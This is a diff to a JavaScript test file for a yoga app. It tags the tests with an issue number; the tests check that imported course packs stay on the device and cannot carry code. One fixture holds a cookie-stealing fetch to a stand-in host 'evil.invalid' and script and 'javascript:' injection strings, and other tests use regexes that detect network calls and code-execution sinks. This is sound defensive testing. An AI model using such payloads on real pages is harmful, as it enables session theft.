@@ -1,3 +1,4 @@
+// issue 1656: the store apps keep what a person imports (coach GLB, course pack) on the device, and a pack is data only.
 // Store apps (iPhone, Android, Mac, Windows): a file the person imports from their own device stays on the device, and a
 // course pack is data only (Agent 3, 2026-12-22: 「商店版的本機匯入檔案不會送到主機，課程包只能是資料不能夾帶程式」).
 // The local imports are the 課程包 card (src/flow/pack-panel.js → src/courses/pack.js, kept in localStorage) and 換教練
@@ -44,7 +45,7 @@ const packText = (extra = {}) => JSON.stringify({ format: 'yoga2-course-pack/1',
   courses: [{ id: 'c1', name: '我的上舉課', lessons: ['reach'] }], ...extra });
 
 for (const app of APPS) {
-  test(`${app} app: an imported course pack (file or pasted) and coach GLB are kept on the device; nothing is sent anywhere`, async () => {
+  test(`issue 1656: ${app} app: an imported course pack (file or pasted) and coach GLB are kept on the device; nothing is sent anywhere`, async () => {
     const net = watchNetwork(app);
     try {
       const { setupPackPanel } = await import('../src/flow/pack-panel.js');
@@ -85,7 +86,7 @@ function importsOf(entry) {
 const code = (src) => src.replace(/\/\*[\s\S]*?\*\//g, '').replace(/(^|[^:\\'"`])\/\/.*$/gm, '$1');
 const NETWORK = /\b(fetch|XMLHttpRequest|sendBeacon|WebSocket|EventSource)\b|\bimport\s*\(/;
 
-test('the course-pack import path has no network at all, and the coach-GLB path only downloads the app\'s own coaches', () => {
+test('issue 1656: the course-pack import path has no network at all, and the coach-GLB path only downloads the app\'s own coaches', () => {
   for (const [entry, allowed] of [['src/flow/pack-panel.js', []], ['src/coach/model/coach-glb.js', ['src/devices/net/index.js', 'src/devices/net/file.js']]]) {
     const files = importsOf(entry);
     for (const [file, src] of files) {
@@ -100,7 +101,7 @@ test('the course-pack import path has no network at all, and the coach-GLB path 
   assert.match(glb, /net\.get\(coachFile\(c\.file, c\.sha\)/, 'and only the app\'s own coach file');
 });
 
-test('the 回報問題 report and the debug bundle do not carry imported course packs or coach GLBs', () => {
+test('issue 1656: the 回報問題 report and the debug bundle do not carry imported course packs or coach GLBs', () => {
   const reportFiles = ['src/flow/report-core.js', 'src/flow/report-panel.js', ...readdirSync(resolve(root, 'src/logs')).map((f) => `src/logs/${f}`)];
   for (const f of reportFiles.filter((f) => f.endsWith('.js'))) {
     const src = code(read(f));
@@ -109,7 +110,7 @@ test('the 回報問題 report and the debug bundle do not carry imported course 
 });
 
 // Course packs are data: JSON, read field by field (readPack), shown as text. Nothing in one is run, imported, or used as markup.
-test('a course pack is JSON data only: the files on GitHub and in the app are plain data', () => {
+test('issue 1656: a course pack is JSON data only: the files on GitHub and in the app are plain data', () => {
   for (const f of readdirSync(resolve(root, 'course-packs')).filter((f) => f.endsWith('.json'))) JSON.parse(read(`course-packs/${f}`));
   for (const f of readdirSync(resolve(root, 'src/courses/packs')).filter((f) => f.endsWith('.js'))) {
     const body = code(read(`src/courses/packs/${f}`)).trim();
@@ -120,7 +121,7 @@ test('a course pack is JSON data only: the files on GitHub and in the app are pl
   assert.match(read('src/index.html'), /<input id="coach-glb" type="file" accept="\.glb,model\/gltf-binary">/);
 });
 
-test('a course pack cannot carry code: extra fields are dropped, __proto__ changes nothing, script text stays text', async () => {
+test('issue 1656: a course pack cannot carry code: extra fields are dropped, __proto__ changes nothing, script text stays text', async () => {
   const { readPack } = await import('../src/courses/pack.js');
   const evil = JSON.parse(packText({ script: `fetch('https://evil.invalid/?'+document.cookie)//${MARK}-script`, onload: `${MARK}-onload`, import: `./x.js#${MARK}-import`,
     lessons: [{ ...JSON.parse(packText()).lessons[0], run: `${MARK}-run`, name: '<script>x</script>', english: 'javascript:alert(1)' }] }));
@@ -134,7 +135,7 @@ test('a course pack cannot carry code: extra fields are dropped, __proto__ chang
   assert.ok(strings.includes('<script>x</script>'), 'markup in a name is kept as plain text');
 });
 
-test('pack text reaches the page only as text: no markup, eval, Function or dynamic import on the pack path', () => {
+test('issue 1656: pack text reaches the page only as text: no markup, eval, Function or dynamic import on the pack path', () => {
   for (const f of ['src/courses/pack.js', 'src/flow/pack-panel.js', 'src/coach/lesson/course.js']) {
     assert.doesNotMatch(code(read(f)), /innerHTML|outerHTML|insertAdjacentHTML|document\.write|\beval\s*\(|\bnew Function\b|\bFunction\s*\(|\bimport\s*\(|setAttribute\(\s*['"]on/, f);
   }
